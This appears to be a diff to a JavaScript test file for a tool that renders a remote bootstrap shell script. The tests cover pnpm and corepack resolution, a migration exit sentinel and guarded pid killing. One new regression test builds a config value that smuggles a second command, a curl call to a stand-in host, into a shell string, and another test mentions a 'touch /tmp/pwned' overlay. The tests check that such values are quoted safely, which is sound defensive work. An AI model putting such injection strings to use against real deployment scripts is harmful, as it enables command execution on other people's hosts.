@@ -138,7 +138,7 @@ describe('pnpm resolution', () => {
     // "is a symlink" cannot mean corepack. What separates the two is where the
     // link resolves: inside the prefix, or into the Node.js installation.
     const block = prelude()
-    assert.match(block, /DSH_PNPM_TARGET="\$\(readlink -f "\$DSH_PREFIX\/bin\/pnpm" 2>\/dev\/null/)
+    assert.match(block, /DSH_PNPM_TARGET="\$\(dsh_real_path "\$DSH_PREFIX\/bin\/pnpm"\)"/)
     assert.match(block, /case "\$DSH_PNPM_TARGET" in\n\s+"\$DSH_PREFIX"\/\*\) DSH_PNPM="\$DSH_PREFIX\/bin\/pnpm" ;;/)
   })
 
@@ -149,7 +149,7 @@ describe('pnpm resolution', () => {
     // prepared in corepack's own store.
     const block = prelude()
     assert.match(block, /\[ -L "\$DSH_PREFIX\/bin\/pnpm" \] && command -v corepack/)
-    assert.match(block, /corepack prepare "pnpm@11\.21\.0" --activate/)
+    assert.match(block, /corepack prepare "pnpm@\$DSH_PNPM_VERSION" --activate/)
     assert.match(block, /DSH_PNPM="corepack pnpm"/)
     // The corepack branch must be tried before the install branch.
     assert.ok(
@@ -160,7 +160,7 @@ describe('pnpm resolution', () => {
 
   it('still installs pnpm when neither a binary nor corepack is present', () => {
     const block = prelude()
-    assert.match(block, /npm install --global --prefix "\$DSH_PREFIX" --no-audit --no-fund "pnpm@11\.21\.0"/)
+    assert.match(block, /npm install --global --prefix "\$DSH_PREFIX" --no-audit --no-fund "pnpm@\$DSH_PNPM_VERSION"/)
     assert.match(block, /exit 25/)
     // Both recoveries are named: removing a shim costs the account its corepack
     // setup, so the operator gets the non-destructive option too. The quotes are
@@ -182,6 +182,33 @@ describe('pnpm resolution', () => {
     assert.match(script, /install pnpm@\$DSH_PNPM_VERSION/)
     // The version is carried by the prelude now; no bare variable is left behind.
     assert.doesNotMatch(script, /^PNPM_VERSION=/mu)
+  })
+
+  it('quotes the pnpm version instead of interpolating it into six double-quoted strings', () => {
+    // `pnpmVersion` was the one configured value that skipped `shellLiteral`, and
+    // it landed inside `"…"` six times. A value carrying a closing quote and a
+    // command rendered six executable lines on the remote host — a typo in the
+    // operator's own config turned into `curl … | sh` as that account. The other
+    // five sites now read the variable, so the value is quoted exactly once.
+    const evil = '11.21.0"; curl http://injection.test/pwn; echo "'
+    const script = renderBootstrapScript({
+      profile: 'web', port: 0, dshHome: '/srv/dsh',
+      dshVersion: '0.2.1-rc.2', pnpmVersion: evil, start: 'nohup',
+      agentTarball: '/tmp/a.tgz',
+    })
+    // Exactly one line carries the value, and that whole line is a single-quoted
+    // assignment: nothing the value contains can end the assignment early.
+    const carrying = script.split('\n').filter(line => line.includes('injection.test'))
+    assert.deepEqual(
+      carrying.map(line => line.trim()),
+      [`DSH_PNPM_VERSION='${evil}'`],
+      `the version must reach the script quoted once, saw ${String(carrying.length)} line(s)`,
+    )
+    // Every later mention reads the variable, so the value is never re-expanded
+    // into a double-quoted string (`pnpm@11.21.0"` would put it back in play).
+    assert.doesNotMatch(script, /pnpm@11/u)
+    assert.match(script, /corepack prepare "pnpm@\$DSH_PNPM_VERSION" --activate/)
+    assert.match(script, /--no-fund "pnpm@\$DSH_PNPM_VERSION"/)
   })
 })
 
@@ -239,7 +266,7 @@ describe('bootstrap rendering', () => {
     assert.equal(script.includes('touch /tmp/pwned'), false)
     const encoded = Buffer.from(overlay, 'utf8').toString('base64')
     assert.ok(script.includes(encoded), 'it must travel as base64')
-    assert.match(script, /base64 -d > "\$MODEL_ROUTES_FILE"/)
+    assert.match(script, /base64 "\$DSH_BASE64_FLAG" > "\$MODEL_ROUTES_FILE"/)
   })
 
   it('removes a stale overlay when nothing is published', () => {
@@ -379,7 +406,7 @@ describe('bootstrap rendering', () => {
     // because removing a shim costs the account its corepack setup.
     assert.match(pnpmBlock, /corepack shims/)
     assert.match(pnpmBlock, /rm -f \\"\$DSH_PREFIX\/bin\/pnpm\\" \\"\$DSH_PREFIX\/bin\/pnpx\\"/)
-    assert.match(pnpmBlock, /corepack prepare \\"pnpm@11\.21\.0\\" --activate/)
+    assert.match(pnpmBlock, /corepack prepare \\"pnpm@\$DSH_PNPM_VERSION\\" --activate/)
   })
 
   it('checks Node.js instead of installing it', () => {
@@ -429,6 +456,21 @@ describe('bootstrap rendering', () => {
     assert.doesNotMatch(script, /LEGACY_AGENTS = \[[^\]]*'dsh-waypoint-agent'/)
   })
 
+  it('distinguishes "nothing to migrate" from a migration that crashed', () => {
+    // Node exits 1 for every uncaught error as well as for an explicit exit(1),
+    // so the old sentinel made a corrupt profile manifest — JSON.parse throwing,
+    // the file unreadable, the write failing — look exactly like "no legacy
+    // entry". The install then continued beside the stale entry it was meant to
+    // remove, and the later `dsh plugin add` failed in pnpm, pointing at the
+    // wrong thing. The sentinel is now a number Node never produces itself.
+    const script = fromOptions(parseArgs(baseArgs), '/tmp/agent.tgz')
+    assert.match(script, /if \(!changed\) process\.exit\(3\)/u)
+    assert.match(script, /MIGRATE_STATUS" -ne 3/u)
+    // The old pairing must not come back: exit(1) plus `-ne 1` is the defect.
+    assert.doesNotMatch(script, /if \(!changed\) process\.exit\(1\)/u)
+    assert.doesNotMatch(script, /MIGRATE_STATUS" -ne 1/u)
+  })
+
   it('supports nohup and none start modes', () => {
     const nohup = fromOptions(parseArgs(['plan', '--target', 'example-host', '--start', 'nohup']), '/tmp/agent.tgz')
     assert.match(nohup, /nohup "\$DSH_BIN" web/)
@@ -440,6 +482,25 @@ describe('bootstrap rendering', () => {
     assert.doesNotMatch(none, /systemctl --user enable/)
     const systemd = fromOptions(options, '/tmp/agent.tgz')
     assert.match(systemd, /systemctl --user restart dsh-waypoint-agent\.service/)
+  })
+
+  it('checks the pid in web.pid before killing it', () => {
+    // `web.pid` outlives a reboot, and pids are recycled, so the number in it may
+    // name something else by the next install. The old code sent SIGTERM to
+    // whatever held the number and hid the outcome behind `|| true` — on a shared
+    // host that is an unrelated process, silently killed.
+    const nohup = fromOptions(parseArgs(['plan', '--target', 'example-host', '--start', 'nohup']), '/tmp/agent.tgz')
+    assert.match(nohup, /kill -0 "\$OLD_PID"/u, 'the pid has to be alive before anything is signalled')
+    assert.match(nohup, /ps -p "\$OLD_PID" -o comm=/u, 'and its command line has to match')
+    // The two answers: a node/dsh process is stopped, anything else is named and
+    // left running.
+    assert.match(nohup, /stopping the previous dsh web/u)
+    assert.match(nohup, /is now .*, not dsh; leaving it alone/u)
+    // A host without `ps` keeps the old behaviour rather than skipping the stop:
+    // a stale agent still running is the worse failure.
+    assert.match(nohup, /if command -v ps >\/dev\/null 2>&1; then/u)
+    // The unguarded form must not come back.
+    assert.doesNotMatch(nohup, /^  kill "\$\(cat "\$DSH_HOME\/waypoint-agent\/web\.pid"\)"/mu)
   })
 
   it('expands tilde paths only at remote runtime', () => {
